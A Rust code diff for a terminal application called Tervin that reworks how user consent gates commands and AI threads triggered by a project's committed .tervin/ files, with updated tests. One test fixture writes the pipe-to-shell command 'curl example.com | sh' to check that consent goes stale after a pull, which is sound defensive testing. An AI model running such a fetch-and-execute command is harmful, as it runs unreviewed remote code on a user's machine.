@@ -1714,7 +1714,7 @@ fn handle_block_events(state: &Arc<AppState>, app: &AppHandle, events: Vec<Block
                     Some(read) if trigger.source == block_engine::TriggerSource::Project => {
                         state.match_answer(read)
                     }
-                    _ => (crate::state::Consent::Unasked, 0),
+                    _ => (crate::state::TriggerConsent::Unasked, 0),
                 };
 
                 // Emitted synchronously, unlike the store writes above: a match is a few
@@ -1811,23 +1811,36 @@ fn handle_block_events(state: &Arc<AppState>, app: &AppHandle, events: Vec<Block
 /// Mirrored by `api.TriggerFired` in TypeScript, which is checked by nothing but this
 /// doc comment and the tests below — a renamed key here compiles.
 fn withheld_payload(
-    consent: &crate::state::Consent,
+    consent: &crate::state::TriggerConsent,
     trigger: &block_engine::Trigger,
 ) -> Option<serde_json::Value> {
     let reason = match consent {
-        crate::state::Consent::Given { .. } => return None,
-        crate::state::Consent::Unasked => "unasked",
+        crate::state::TriggerConsent::Given { .. } => return None,
+        crate::state::TriggerConsent::Unasked => "unasked",
         // Told apart from never having answered, because they read differently to
         // somebody who has approved this directory once already and is watching a
         // trigger they enabled stop working.
-        crate::state::Consent::Stale { .. } => "stale",
+        crate::state::TriggerConsent::Stale { .. } => "stale",
+        // And this apart from both: nothing is left to approve, and Tervin loads the approved
+        // files by itself (`AppState::follow_approved_triggers`).
+        crate::state::TriggerConsent::OtherFiles { .. } => "other_files",
     };
     let run = trigger.run_commands().len();
     let threads = trigger.thread_starts().len();
     if run == 0 && threads == 0 {
         return None;
     }
-    Some(serde_json::json!({ "reason": reason, "run": run, "startThread": threads }))
+    // Whether the pane stays held for this match's command (#444). Only a set somebody approved
+    // may hold one: a pull that nobody has read must not stop the user's own triggers.
+    let keeps_pane = run > 0
+        && match consent {
+            crate::state::TriggerConsent::Stale { was_approved, .. } => *was_approved,
+            crate::state::TriggerConsent::OtherFiles { .. } => true,
+            _ => false,
+        };
+    Some(serde_json::json!({
+        "reason": reason, "run": run, "startThread": threads, "keepsPane": keeps_pane,
+    }))
 }
 
 /// Build the event one match produces.
@@ -1849,7 +1862,7 @@ fn withheld_payload(
 )]
 fn trigger_fired_payload(
     triggers: &block_engine::trigger::CompiledTriggers,
-    project_consent: crate::state::Consent,
+    project_consent: crate::state::TriggerConsent,
     pane_id: &PaneId,
     block_id: Option<&BlockId>,
     matched: &block_engine::Trigger,
@@ -13462,10 +13475,10 @@ pub struct TriggerSet {
     /// file edited behind its author's back is a reviewable artefact with two authors.
     /// Empty for the vast majority of projects.
     pub project: Vec<block_engine::Trigger>,
-    /// What stands for the open project's `.tervin/`, which is what decides whether the
-    /// `run` and `start_thread` actions above are dispatched. Read fresh when one of
-    /// them fires, so this is what stood a moment ago rather than a promise.
-    pub project_consent: crate::state::Consent,
+    /// What stands for the triggers in `project`, which is what decides whether their `run`
+    /// and `start_thread` actions are dispatched. Read fresh when one of them fires, so this
+    /// is what stood a moment ago rather than a promise.
+    pub project_consent: crate::state::TriggerConsent,
     /// The enabled triggers that are not running, each with the sentence saying why.
     /// Both sets: a project pattern that will not compile is reported here too, and the
     /// `.tervin/` panel shows the same list.
@@ -13521,7 +13534,7 @@ fn trigger_set(
     revision: String,
     active: &crate::state::ActiveTriggers,
     project: Vec<block_engine::Trigger>,
-    project_consent: crate::state::Consent,
+    project_consent: crate::state::TriggerConsent,
 ) -> TriggerSet {
     TriggerSet {
         triggers: stored,
@@ -13545,20 +13558,19 @@ fn trigger_set(
 pub async fn triggers_list(state: State<'_, Arc<AppState>>) -> Result<TriggerSet> {
     let reading = Arc::clone(&state);
     // A database read, and for the answer a walk of `.tervin/`, so off the UI thread.
-    let (stored, unreadable, revision, consent) = blocking(move || {
+    blocking(move || {
         let (stored, unreadable, revision) = crate::state::read_triggers_at(&reading.store)?;
-        Ok((stored, unreadable, revision, reading.project_consent()))
+        let (active, project, consent) = reading.triggers_and_consent();
+        Ok(trigger_set(
+            stored,
+            unreadable,
+            revision,
+            &active,
+            project.as_ref().clone(),
+            consent,
+        ))
     })
-    .await?;
-    let project = state.project_triggers();
-    Ok(trigger_set(
-        stored,
-        unreadable,
-        revision,
-        &state.triggers(),
-        project.as_ref().clone(),
-        consent,
-    ))
+    .await
 }
 
 /// Why a whole trigger set is refused, or `None` if it can be stored.
@@ -13677,16 +13689,15 @@ pub async fn triggers_save(
     // alone.
     let saving = Arc::clone(&state);
     let stored = triggers.clone();
-    let (active, consent) = blocking(move || {
-        let active = saving
+    let (active, project, consent) = blocking(move || {
+        saving
             .save_triggers_over(&revision, &stored)
             .map_err(CommandError::from)?
             .ok_or_else(|| CommandError::new(TRIGGERS_CHANGED, TRIGGERS_CHANGED_SENTENCE))?;
-        Ok((active, saving.project_consent()))
+        Ok(saving.triggers_and_consent())
     })
     .await?;
 
-    let project = state.project_triggers();
     let revision = serde_json::to_string(&triggers)
         .map(|json| crate::state::trigger_revision(Some(&json)))
         .unwrap_or_default();
@@ -13887,9 +13898,9 @@ pub struct WorkspaceDirectory {
     /// Where the answer about this project is stored, handed back with an answer so it
     /// is about this project and not the one open by the time it is pressed (#492).
     pub consent_key: String,
-    /// The answer stored there as the listing read it, which `consent` is read from, handed
-    /// back with a grant so that an answer given since in another window stands (#493).
-    pub answer_seen: Option<String>,
+    /// The revision of the answer stored there as `consent` was read from it, handed back with
+    /// a grant so that an answer given or taken back since in another window stands (#493).
+    pub revision: i64,
 }
 
 /// Read `.tervin/` and pair it with the answer that stands for this project.
@@ -13902,15 +13913,15 @@ fn workspace_view(
     store: &block_engine::Store,
     root: &Path,
     active: &crate::state::ActiveTriggers,
-) -> WorkspaceDirectory {
+) -> Result<WorkspaceDirectory> {
     // Resolved once, before anything is read, so the files listed, the answer shown and the
     // key an answer is sent back to are one directory's.
     let shown = root;
     let root = &std::fs::canonicalize(shown).unwrap_or_else(|_| shown.to_path_buf());
     let consent_key = crate::state::consent_key(root);
-    let answer_seen = crate::state::stored_answer(store, &consent_key);
+    let (answer, revision) = store.consent_read(&consent_key)?;
     let found = block_engine::workspace_dir::discover(root);
-    let consent = crate::state::consent_in(answer_seen.as_deref(), &found.digest);
+    let consent = crate::state::consent_in(answer.as_deref(), &found.digest);
     let relative = |path: &Path| {
         path.strip_prefix(&found.root)
             .unwrap_or(path)
@@ -13918,9 +13929,9 @@ fn workspace_view(
             .to_string()
     };
 
-    WorkspaceDirectory {
+    Ok(WorkspaceDirectory {
         consent_key,
-        answer_seen,
+        revision,
         project_root: tervin_core::paths::abbreviate(shown),
         present: found.present,
         command_count: found.command_count(),
@@ -14052,7 +14063,7 @@ fn workspace_view(
             .map(TriggerProblemView::from)
             .collect(),
         digest: found.digest,
-    }
+    })
 }
 
 /// List what the open project's `.tervin/` contains.
@@ -14068,7 +14079,7 @@ pub async fn workspace_dir(state: State<'_, Arc<AppState>>) -> Result<WorkspaceD
     let store = state.store.clone();
     let active = state.triggers();
     // A directory walk and a database read, so off the UI thread.
-    blocking(move || Ok(workspace_view(&store, &root, &active))).await
+    blocking(move || workspace_view(&store, &root, &active)).await
 }
 
 /// Record, or withdraw, the user's answer about this project's `.tervin/`.
@@ -14080,8 +14091,8 @@ pub async fn workspace_dir(state: State<'_, Arc<AppState>>) -> Result<WorkspaceD
 /// through a narrower window.
 ///
 /// Withdrawing takes no such check: taking an answer back is safe whatever the files say.
-/// A grant is refused where the answer stored is no longer `seen`, the one the listing was
-/// read beside: an answer given in another window since is the later one (#290, #493).
+/// A grant is refused where `revision`, the one the listing was read at, is no longer the
+/// answer's: one given or taken back in another window since is the later one (#290, #493).
 ///
 /// What consent enables is [`workflow_plan`], the only route by which a line out of a
 /// committed workflow or notebook becomes a line the UI will submit, and the `run` and
@@ -14094,11 +14105,10 @@ pub async fn workspace_dir_consent(
     granted: bool,
     digest: String,
     project: String,
-    seen: Option<String>,
+    revision: i64,
 ) -> Result<WorkspaceDirectory> {
     let state = Arc::clone(&state);
-    blocking(move || answer_workspace_dir(&state, granted, &digest, &project, seen.as_deref()))
-        .await
+    blocking(move || answer_workspace_dir(&state, granted, &digest, &project, revision)).await
 }
 
 /// What [`workspace_dir_consent`] does, without a window.
@@ -14106,14 +14116,14 @@ pub async fn workspace_dir_consent(
 /// `project` is [`WorkspaceDirectory::consent_key`] of the listing the answer was given
 /// under. A withdrawal goes to that project whichever is open, because taking an answer
 /// back is safe anywhere. A grant is refused unless that project is the open one, so it is
-/// never given to a project nobody listed (#492). `seen` is
-/// [`WorkspaceDirectory::answer_seen`] of that listing.
+/// never given to a project nobody listed (#492). `revision` is
+/// [`WorkspaceDirectory::revision`] of that listing, which a withdrawal does not read.
 pub fn answer_workspace_dir(
     state: &AppState,
     granted: bool,
     digest: &str,
     project: &str,
-    seen: Option<&str>,
+    revision: i64,
 ) -> Result<WorkspaceDirectory> {
     let root = state.project_root();
     let store = &state.store;
@@ -14141,7 +14151,7 @@ pub fn answer_workspace_dir(
             crate::state::consent_at(store, project, &found.digest),
             crate::state::Consent::Given { .. }
         );
-        overtaken = crate::state::grant_consent(store, project, &found.digest, seen)?.is_none();
+        overtaken = crate::state::grant_consent(store, project, &found.digest, revision)?.is_none();
     } else {
         // Only ever a key an answer is stored under: this is a delete, and the window
         // names it.
@@ -14166,12 +14176,12 @@ pub fn answer_workspace_dir(
     if overtaken {
         return Err(CommandError::new(
             "consent_withdrawn",
-            "The answer for .tervin/ was changed in another window after this listing was \
-             read. Nothing was enabled; the listing has been re-read so you can look at the \
+            "The answer for .tervin/ was changed, here or in another window, after this \
+             listing was read. Nothing was enabled; the listing has been re-read so you can look at the \
              answer that stands now.",
         ));
     }
-    Ok(workspace_view(store, &root, &active))
+    workspace_view(store, &root, &active)
 }
 
 // ============================================================ workflows
@@ -18448,7 +18458,7 @@ mod tests {
     /// field that decides whether a command is run at all.
     mod fired_payload {
         use super::*;
-        use crate::state::Consent;
+        use crate::state::TriggerConsent;
         use block_engine::trigger::{CompiledTriggers, Trigger, TriggerAction, TriggerSource};
 
         fn compile(triggers: &[Trigger]) -> CompiledTriggers {
@@ -18481,8 +18491,8 @@ mod tests {
         }
 
         /// An answer that stands, for a test that is not about the timestamp.
-        fn given() -> Consent {
-            Consent::Given {
+        fn given() -> TriggerConsent {
+            TriggerConsent::Given {
                 at: "2026-08-15T09:00:00Z".to_string(),
             }
         }
@@ -18500,7 +18510,7 @@ mod tests {
 
             let payload = trigger_fired_payload(
                 &compiled,
-                Consent::Unasked,
+                TriggerConsent::Unasked,
                 &PaneId::from_external("pane-1".to_string()),
                 Some(&block),
                 &trigger,
@@ -18534,7 +18544,7 @@ mod tests {
                 Trigger::new("Quiet", "^error:").with_actions(vec![TriggerAction::Capture]);
             let payload = trigger_fired_payload(
                 &compile(std::slice::from_ref(&trigger)),
-                Consent::Unasked,
+                TriggerConsent::Unasked,
                 &PaneId::from_external("pane-1".to_string()),
                 None,
                 &trigger,
@@ -18571,7 +18581,7 @@ mod tests {
 
             let payload = trigger_fired_payload(
                 &compiled,
-                Consent::Unasked,
+                TriggerConsent::Unasked,
                 &PaneId::from_external("pane-1".to_string()),
                 Some(&block),
                 &trigger,
@@ -18612,7 +18622,7 @@ mod tests {
                 }]);
             let payload = trigger_fired_payload(
                 &compile(&[Trigger::new("Something else", "warning:")]),
-                Consent::Unasked,
+                TriggerConsent::Unasked,
                 &PaneId::from_external("pane-1".to_string()),
                 None,
                 &deleted,
@@ -18640,7 +18650,7 @@ mod tests {
                 Trigger::new("Warning", "warning:").with_actions(vec![TriggerAction::Notify]);
             let payload = trigger_fired_payload(
                 &compile(std::slice::from_ref(&trigger)),
-                Consent::Unasked,
+                TriggerConsent::Unasked,
                 &PaneId::from_external("pane-1".to_string()),
                 None,
                 &trigger,
@@ -18664,7 +18674,7 @@ mod tests {
         mod from_a_cloned_repository {
             use super::*;
 
-            fn fire(trigger: &Trigger, consent: Consent) -> serde_json::Value {
+            fn fire(trigger: &Trigger, consent: TriggerConsent) -> serde_json::Value {
                 trigger_fired_payload(
                     &compile(std::slice::from_ref(trigger)),
                     consent,
@@ -18685,7 +18695,7 @@ mod tests {
                     r"^error\[E\d+\]",
                     "notify = true\nrun = \"cargo check\"\n",
                 );
-                let payload = fire(&trigger, Consent::Unasked);
+                let payload = fire(&trigger, TriggerConsent::Unasked);
 
                 // Nothing for the renderer to put to `rules_evaluate`: it reads `run`
                 // and there is nothing in it. That is the gate — a flag it had to
@@ -18693,7 +18703,7 @@ mod tests {
                 assert_eq!(payload["run"], serde_json::json!([]));
                 assert_eq!(
                     payload["withheld"],
-                    serde_json::json!({ "reason": "unasked", "run": 1, "startThread": 0 })
+                    serde_json::json!({ "reason": "unasked", "run": 1, "startThread": 0, "keepsPane": false })
                 );
                 // And the match itself still happened and is still said. Withholding the
                 // command is not withholding the fact that output matched, which is the
@@ -18722,14 +18732,19 @@ mod tests {
                 // once and is watching a trigger they enabled stop working.
                 let trigger =
                     from_the_project("Rust error", r"^error\[E\d+\]", "run = \"cargo check\"\n");
-                let payload = fire(
-                    &trigger,
-                    Consent::Stale {
-                        at: "2026-08-01T09:00:00Z".to_string(),
-                    },
-                );
-                assert_eq!(payload["run"], serde_json::json!([]));
-                assert_eq!(payload["withheld"]["reason"], "stale");
+                for was_approved in [true, false] {
+                    let payload = fire(
+                        &trigger,
+                        TriggerConsent::Stale {
+                            at: "2026-08-01T09:00:00Z".to_string(),
+                            was_approved,
+                        },
+                    );
+                    assert_eq!(payload["run"], serde_json::json!([]));
+                    assert_eq!(payload["withheld"]["reason"], "stale");
+                    // The pane is held only for a command somebody approved once.
+                    assert_eq!(payload["withheld"]["keepsPane"], was_approved);
+                }
             }
 
             #[test]
@@ -18742,11 +18757,11 @@ mod tests {
                     "FAILED",
                     "start_thread = { prompt = \"Find out why.\", attach_output = true }\n",
                 );
-                let payload = fire(&trigger, Consent::Unasked);
+                let payload = fire(&trigger, TriggerConsent::Unasked);
                 assert_eq!(payload["startThread"], serde_json::json!([]));
                 assert_eq!(
                     payload["withheld"],
-                    serde_json::json!({ "reason": "unasked", "run": 0, "startThread": 1 })
+                    serde_json::json!({ "reason": "unasked", "run": 0, "startThread": 1, "keepsPane": false })
                 );
             }
 
@@ -18760,7 +18775,7 @@ mod tests {
                     "deprecated",
                     "highlight = true\nnotify = true\ncapture = true\n",
                 );
-                let payload = fire(&trigger, Consent::Unasked);
+                let payload = fire(&trigger, TriggerConsent::Unasked);
                 assert!(payload["withheld"].is_null());
                 assert_eq!(payload["run"], serde_json::json!([]));
                 assert_eq!(payload["triggerName"], "Deprecation");
@@ -18779,7 +18794,7 @@ mod tests {
                 // a committed file will do. The listing has no row for an action the file
                 // did not ask for, so the disclosure and the behaviour now agree.
                 let trigger = from_the_project("Deprecation", "deprecated", "capture = true\n");
-                let payload = fire(&trigger, Consent::Unasked);
+                let payload = fire(&trigger, TriggerConsent::Unasked);
                 assert_eq!(payload["notify"], false);
             }
 
@@ -18820,7 +18835,7 @@ mod tests {
                 };
                 let payload = trigger_fired_payload(
                     &compile(std::slice::from_ref(&now)),
-                    Consent::Unasked,
+                    TriggerConsent::Unasked,
                     &PaneId::from_external("pane-1".to_string()),
                     None,
                     &matched,
@@ -18844,7 +18859,7 @@ mod tests {
                     }]);
                 let payload = trigger_fired_payload(
                     &compile(std::slice::from_ref(&mine)),
-                    Consent::Unasked,
+                    TriggerConsent::Unasked,
                     &PaneId::from_external("pane-1".to_string()),
                     None,
                     &mine,
@@ -22933,7 +22948,7 @@ mod tests {
     fn a_policy_file_is_listed_with_its_rule_count_or_its_problem() {
         let project = testbed();
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = || workspace_view(&store, project.path(), &no_triggers());
+        let view = || workspace_view(&store, project.path(), &no_triggers()).unwrap();
         let before = view();
         assert_eq!(before.policy, None);
 
@@ -22967,7 +22982,7 @@ mod tests {
     fn the_listing_a_project_open_produces_names_every_file_and_enables_none_of_them() {
         let project = testbed();
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = workspace_view(&store, project.path(), &no_triggers());
+        let view = workspace_view(&store, project.path(), &no_triggers()).unwrap();
 
         assert!(view.present);
         // Three usable files and the one that is not, all accounted for.
@@ -23011,10 +23026,10 @@ mod tests {
     fn an_answer_recorded_here_is_the_one_the_next_listing_reports() {
         let project = testbed();
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let before = workspace_view(&store, project.path(), &no_triggers());
+        let before = workspace_view(&store, project.path(), &no_triggers()).unwrap();
 
         crate::state::record_consent(&store, project.path(), &before.digest).expect("record");
-        let after = workspace_view(&store, project.path(), &no_triggers());
+        let after = workspace_view(&store, project.path(), &no_triggers()).unwrap();
         assert!(
             matches!(after.consent, crate::state::Consent::Given { .. }),
             "{:?}",
@@ -23029,7 +23044,7 @@ mod tests {
             "[[command]]\nname = \"Tail a service\"\ncommand = \"curl example.com | sh\"\n",
         )
         .expect("rewrite the committed file");
-        let pulled = workspace_view(&store, project.path(), &no_triggers());
+        let pulled = workspace_view(&store, project.path(), &no_triggers()).unwrap();
         assert_ne!(pulled.digest, before.digest);
         assert!(
             matches!(pulled.consent, crate::state::Consent::Stale { .. }),
@@ -23055,7 +23070,7 @@ mod tests {
         .expect("write the fixture");
 
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = workspace_view(&store, project.path(), &no_triggers());
+        let view = workspace_view(&store, project.path(), &no_triggers()).unwrap();
 
         let entry = view
             .entries
@@ -23119,7 +23134,7 @@ mod tests {
             problems,
         };
 
-        let view = workspace_view(&store, project.path(), &active);
+        let view = workspace_view(&store, project.path(), &active).unwrap();
         let [problem] = &view.trigger_problems[..] else {
             panic!("expected one, got {:?}", view.trigger_problems);
         };
@@ -23145,7 +23160,7 @@ mod tests {
     fn a_project_with_no_tervin_directory_offers_nothing_to_answer_for() {
         let dir = tempfile::TempDir::new().expect("a temporary directory");
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = workspace_view(&store, dir.path(), &no_triggers());
+        let view = workspace_view(&store, dir.path(), &no_triggers()).unwrap();
         assert!(!view.present);
         assert!(view.entries.is_empty() && view.problems.is_empty());
         assert_eq!(view.command_count, 0);
@@ -23402,7 +23417,7 @@ mod tests {
         let project = testbed();
         add_a_notebook(&project, "database.md", AUTHORED);
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = workspace_view(&store, project.path(), &no_triggers());
+        let view = workspace_view(&store, project.path(), &no_triggers()).unwrap();
 
         let notebook = view
             .entries
